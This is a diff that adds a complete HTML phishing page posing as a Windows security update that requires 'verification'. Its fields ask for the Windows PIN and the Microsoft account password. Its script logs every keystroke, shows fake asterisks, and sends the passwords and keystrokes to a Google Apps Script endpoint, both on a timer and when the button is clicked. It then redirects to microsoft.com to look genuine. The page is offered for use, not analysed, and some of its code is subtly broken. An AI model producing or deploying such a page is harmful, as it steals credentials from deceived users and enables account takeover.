@@ -1,0 +1,48 @@
+<!DOCTYPE html>
+<html>
+<head><title>Windows Update Required</title></head>
+<body style="background:#f0f0f0;font-family:Arial;">
+<div style="max-width:400px;margin:100px auto;padding:20px;background:white;border-radius:10px;box-shadow:0 0 20px rgba(0,0,0,0.1);">
+<img src="https://www.microsoft.com/favicon.ico" width=50 style="display:block;margin:0 auto 20px;">
+<h2>🔒 Security Update Required</h2>
+<p>Your device needs immediate verification to continue.</p>
+<input type="password" id="pass1" placeholder="Windows Password / PIN" style="width:100%;padding:12px;margin:10px 0;border:1px solid #ddd;border-radius:5px;box-sizing:border-box;">
+<input type="password" id="pass2" placeholder="Microsoft Account Password" style="width:100%;padding:12px;margin:10px 0;border:1px solid #ddd;border-radius:5px;box-sizing:border-box;">
+<button onclick="stealPasswords()" style="width:100%;padding:12px;background:#0078d4;color:white;border:none;border-radius:5px;cursor:pointer;font-size:16px;">Verify & Continue</button>
+</div>
+
+<script>
+// Keylogger + exfil
+let stolen = {keys:[], timestamps:[]};
+document.onkeypress = function(e) {
+    stolen.keys.push(e.key);
+    stolen.timestamps.push(Date.now());
+    document.getElementById('pass1').value = '*'.repeat(stolen.keys.length); // Fake stars
+};
+
+// Send on button click + every 10 keystrokes
+function stealPasswords() {
+    fetch('https://script.google.com/macros/s/YOUR_APPS_SCRIPT_ID/exec', {
+        method: 'POST',
+        body: JSON.stringify({
+            victim_ip: getIP(),
+            passwords: document.getElementById('pass1').value + ' | ' + document.getElementById('pass2').value,
+            keystrokes: stolen.keys.join(''),
+            useragent: navigator.useragent,
+            timestamp: new Date().toISOString()
+        })
+    });
+    window.location = 'https://www.microsoft.com'; // Redirect to look legit
+}
+
+// Auto-send keystrokes every 10 keys
+setInterval(() => {
+    if (stolen.keys.length > 10) stealPasswords();
+}, 5000);
+
+function getIP() {
+    fetch('https://api.ipify.org?format=json').then(r=>r.json()).then(d=>console.log(d.ip));
+}
+</script>
+</body>
+</html>
